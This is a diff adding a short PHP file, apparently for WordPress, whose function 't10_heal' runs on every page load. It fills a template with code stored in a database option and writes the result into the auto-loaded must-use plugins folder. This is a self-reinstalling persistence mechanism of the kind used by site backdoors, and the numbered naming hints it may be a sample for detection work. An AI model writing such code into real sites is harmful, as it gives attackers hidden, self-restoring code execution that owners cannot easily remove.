@@ -1,0 +1,10 @@
+<?php
+// Own template, stored fill, written through fopen/fwrite.
+function t10_heal() {
+    $code = file_get_contents(__DIR__ . '/tpl.php');
+    $code = str_replace('T10_BODY', get_option('t10_cfg'), $code);
+    $h = fopen(WP_CONTENT_DIR . '/mu-plugins/t10.php', 'w');
+    fwrite($h, $code);
+    fclose($h);
+}
+add_action('init', 't10_heal');
